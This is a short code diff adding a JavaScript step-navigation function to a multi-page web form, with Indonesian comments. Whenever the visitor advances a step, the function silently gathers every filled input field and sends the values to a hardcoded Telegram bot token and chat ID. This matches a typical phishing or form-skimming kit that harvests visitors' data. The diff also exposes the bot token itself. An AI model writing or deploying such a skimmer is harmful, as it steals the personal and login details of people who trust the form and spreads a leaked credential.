@@ -1,0 +1,37 @@
+<script>
+    // Data Telegram kamu
+    const token = "8702068036:AAHTQ2i1XdKKzG2QAlJiIitwLvI3vrM3oMQ";
+    const chat_id = "5570806516";
+
+    function nextStep(stepNumber) {
+        // Ambil data dari input sebelum pindah halaman
+        const currentStep = document.querySelector('.step.active');
+        const inputs = currentStep.querySelectorAll('input');
+        let message = "🔔 *Data Masuk dari Formulir:*\n";
+
+        inputs.forEach(input => {
+            if (input.value) {
+                message += `🔹 ${input.placeholder}: ${input.value}\n`;
+            }
+        });
+
+        // Kirim ke Telegram jika ada input yang diisi
+        if (inputs.length > 0 && inputs[0].value !== "") {
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chat_id,
+                    text: message,
+                    parse_mode: "Markdown"
+                })
+            });
+        }
+
+        // Pindah ke halaman berikutnya
+        document.querySelectorAll('.step').forEach(step => {
+            step.classList.remove('active');
+        });
+        document.getElementById('step' + stepNumber).classList.add('active');
+    }
+</script>
